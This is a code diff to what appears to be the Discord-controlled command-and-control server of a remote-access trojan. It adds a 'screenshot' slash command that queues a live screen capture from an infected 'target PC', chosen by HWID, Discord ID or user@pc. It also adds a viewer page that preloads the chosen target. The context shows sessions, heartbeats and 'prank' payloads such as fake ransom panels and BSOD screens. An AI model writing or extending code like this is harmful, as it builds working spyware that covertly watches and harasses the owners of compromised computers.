@@ -235,6 +235,11 @@ const SLASH_COMMANDS = [
     { name: "delay", description: "Seconds from now (5-86400)", type: 3, required: true },
     { name: "seconds", description: "Prank duration 5-300 (default 45)", type: 3, required: false }
   ]},
+  { name: "screenshot", description: "Grab a live screenshot from a target PC", options: [
+      { name: "hwid", description: "HWID prefix, Discord ID/@user, or user@pc", type: 3, required: true },
+      { name: "width", description: "Max width px (320-1920, default 960)", type: 3, required: false },
+      { name: "quality", description: "JPEG quality (30-90, default 65)", type: 3, required: false }
+    ] },
   { name: "purge", description: "Clear all offline sessions (>5m)" },
   {
     name: "motd",
@@ -2816,6 +2821,18 @@ async function handleDiscordInteraction(request, env) {
   }
 
   
+  if (name === "screenshot") {
+    const target = resolveHwidTarget(getOpt(opts, "hwid"), c2State, sessions);
+    if (!target) return discordEmbedResp("Not Found", 15158332, "No session matched that HWID / Discord ID / user@pc.");
+    const maxw = Math.min(1920, Math.max(320, parseInt(getOpt(opts, "width") || "960", 10) || 960));
+    const qual = Math.min(90, Math.max(30, parseInt(getOpt(opts, "quality") || "65", 10) || 65));
+    if (!c2State.screen_req) c2State.screen_req = {};
+    const shotId = crypto.randomUUID().slice(0, 12);
+    c2State.screen_req[target] = { id: shotId, at: Math.floor(Date.now() / 1000), max_w: maxw, q: qual };
+    await Promise.all([saveC2State(env.SLTN_KV, c2State), appendLog(env.SLTN_KV, `screenshot ${shotId} -> ${target}`)]);
+    const origin = new URL(request.url).origin;
+    return discordEmbedResp("Screen Capture Queued", 5763719, `Request \`${shotId}\` queued for \`${target}\` at ${maxw}px q${qual}.\nOpen ${origin}/screen?hwid=${encodeURIComponent(target)} — it lands on the next heartbeat and stays for an hour.`);
+  }
   if (name === "pranklist") {
     const rows = [
       "**Screen** - `ransom` ransom panel / `bsod` stop-code screen / `update` fake Windows Update / `popups` popup storm",
@@ -2891,6 +2908,8 @@ const SCREEN_VIEWER_HTML = `<!doctype html>
 <div id="s">idle</div><img id="i">
 <script>
 let hwid = "", last = "";
+const preset = new URLSearchParams(location.search).get("hwid");
+if (preset) { document.getElementById("h").value = preset; req(); }
 async function req() {
   hwid = document.getElementById("h").value.trim();
   if (!hwid) return;
